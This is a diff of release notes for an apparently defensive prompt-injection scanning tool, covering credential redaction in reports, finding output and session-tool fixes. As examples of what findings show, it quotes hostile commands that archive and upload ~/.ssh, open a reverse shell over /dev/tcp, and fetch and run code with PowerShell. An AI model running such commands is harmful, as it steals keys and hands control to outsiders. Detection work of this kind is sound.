@@ -10,12 +10,12 @@ Action. Work by 0xFrPr adds Russian, seven more ways to hide wording, and attack
 split over several messages. The new `pi-command` says what a shell command would do
 before you approve it. The August study has a
 [correction](RESULTS.md#14-correction-after-publication-2026-12-29).
-671 → 989 tests. 18 prompt scanner rules and 16 skill linter rules, as before. Six
+671 → 1050 tests. 18 prompt scanner rules and 16 skill linter rules, as before. Six
 new IDs for Russian wording, `PI-RU-*`, stand next to the six Arabic ones.
 
-### Corrections of 2026-12-30 and 2026-12-31
+### Corrections of 2026-12-30 to 2027-01-02
 
-Five outside reviews of this unreleased version found these mistakes. Each one was
+Thirteen outside reviews of this unreleased version found these mistakes. Each one was
 reproduced first and has a test now. v2.12.1 has two of them: pins of an earlier
 batch always stayed approved, and some warnings of `check_output_channels` repeat
 the whole address.
@@ -35,19 +35,53 @@ the whole address.
   `scripts/redaction.py`, which hides a value of any length before a report cuts the
   text. Its tests go through every form of every key, because a change of 2026-12-30
   showed OpenAI-style keys of the oldest form again. A password of one to five digits
-  after `curl --user` is hidden too, and no longer taken for a port. A password that
-  nothing in the text gives away cannot be recognized. No finding changes.
-- Hiding cannot keep a danger out of a report. Addresses, files, options and `$(...)`
-  stay readable, also behind a name such as `TOKEN`. What is hidden ends where the
+  after `curl --user` is hidden too, and no longer taken for a port. Whatever stands
+  where only a password can stand is hidden, also when it looks like a file, a host or
+  an option: `sshpass -p notes.txt`. The user name in front of it can hold anything:
+  `curl --user "lina smith:..."` once showed the password. So can the password itself:
+  one that begins with `@` is no file, and `'$ecret'` in single quotes does not name a
+  variable. It does not matter how somebody writes the command: for a shell, `'a b'`,
+  `"a b"`, `a\ b` and `a" "b` are the same word, and now they are for a report as well.
+  Passwords with `'` in them, with `//` or `+` in front or behind a closing quote were
+  shown in part. Tests write the same commands in more than 4,000 ways, for sh, cmd and
+  PowerShell, also inside of `bash -c`. The name of a credential gives its value away in
+  every kind of data. `{"Authorization": "Bearer x"}` was shown, because only the header
+  was known. Now one list of names is used for headers, settings, JSON, XML, and the
+  dictionaries of Python and PowerShell. A record can have the name in one field and the
+  value in another one. It is read as a whole, so the order of the fields and what stands
+  between them do not matter: `{"value": "x", "type": "text", "name": "Authorization"}`.
+  The name can also stand around the value or above it: `<token value="x"/>`,
+  `token.value = "x"`, a table `[token]`, a level `token:` of YAML. A value of YAML is
+  hidden up to its end, also over several words and lines, and the records next to it stay
+  readable in a command as well. A list of arguments
+  is read like a command: `"args": ["--api-key", "x"]`. A password that nothing in the
+  text gives away cannot be recognized. Two tables say
+  [what a report hides, and what it does not](references/command-rules.md#what-a-report-hides-and-what-it-does-not),
+  and their examples are tests. No finding changes.
+- Hiding cannot keep a danger out of a report. Addresses, files, short options and
+  `$(...)` stay readable, also behind a name such as `TOKEN`. A longer option can be a
+  password, as in `X_TOKEN=-abcdef`. It is hidden, and comes back when a finding is
+  about it. What is hidden ends where the
   shell ends the word: a quote inside a password used to cover the rest of the
   command. A value that is hidden only because it is repeated comes back when nobody
   could see the reason for the finding without it. Only the value that is needed comes
-  back, and a password next to it stays hidden.
+  back, and a password next to it stays hidden. A file that a program sends stays readable
+  behind any name, also when there are several: `curl -F token=@a.txt -F token=@b.pdf`.
+  Only one that looks like a password stays hidden behind the name of one.
 - A long command keeps its addresses, programs and files when a report shortens it. It
   used to end after 200 characters, so the place where the data goes could be missing.
-  An open rule shows the program that it is about. For PowerShell, a report shows
+  The part that a finding is about stays as well, also from the middle of a command with
+  100,000 characters. A report says when something is missing.
+- A finding shows every program that it is about, up to ten. It used to show the first
+  one, so a second address could be missing. When it takes two programs to see the
+  reason, as in `tar czf a.tgz ~/.ssh && curl -T a.tgz ADDRESS`, both are shown. When it
+  stands around a program, as in `bash -c 'exec bash -i &>/dev/tcp/HOST/4444'`, the
+  command around it is shown as well. New in the JSON output: `also`, `left_out`,
+  `shortened` and `reason_shown`.
+- An open rule shows the program that it is about. For PowerShell, a report shows
   `iex (iwr ADDRESS)` as a whole, and no longer only `iex`.
-  `scripts/measure_commands.py --show` prints the same text as a report.
+  `scripts/measure_commands.py --show` prints the same texts as a report, and says as
+  well when something is missing.
 - `check_output_channels` names the host and no longer the whole address. The rest
   can hold the data that was about to leave, and findings end up in logs.
 - The documented example for `select_session_tools` stops at `review.blocked`. It
@@ -65,7 +99,8 @@ the whole address.
   together, so a session accepts what it keeps. New: `list_problem` says when a
   session refuses the whole list because of a tool that is not even pinned, and
   `select_session_pages` leaves such tools out. It counts over all pages of a list,
-  also when several threads read lists at the same time, in whatever order.
+  also when several threads read lists at the same time, in whatever order. The cursor
+  that it returns says which list it belongs to, so a page can be asked for again.
 - `ConversationGuard` keeps 20,000 characters in total, as documented. It used to
   keep every message whole. `to_dict()` no longer hands out messages that are too
   old, and `forget_old()` clears an idle chat. No decision changes.
